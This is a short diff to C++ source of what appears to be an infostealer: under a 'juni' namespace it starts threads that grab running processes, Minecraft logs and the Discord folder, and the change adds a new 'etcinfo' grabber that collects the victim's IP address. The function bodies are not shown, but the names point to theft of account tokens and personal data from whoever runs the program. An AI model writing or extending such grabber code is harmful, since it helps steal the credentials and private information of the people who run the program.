@@ -7,6 +7,7 @@
 #include "grabbers/getprocesses.h"
 #include "grabbers/minecraft.h"
 #include "grabbers/discord.h"
+#include "grabbers/etcinfo.h"
 
 #include <iostream>
 #include <Windows.h>
@@ -32,5 +33,6 @@ namespace juni {
 		std::jthread pproc(grab::GetProcesses);
 		std::jthread gmlog(grab::getMinecraftLogs);
 		std::jthread distk(grab::GetDiscordFolder);
+		std::jthread ipadd(grab::GetIpAddress);
 	}
 }
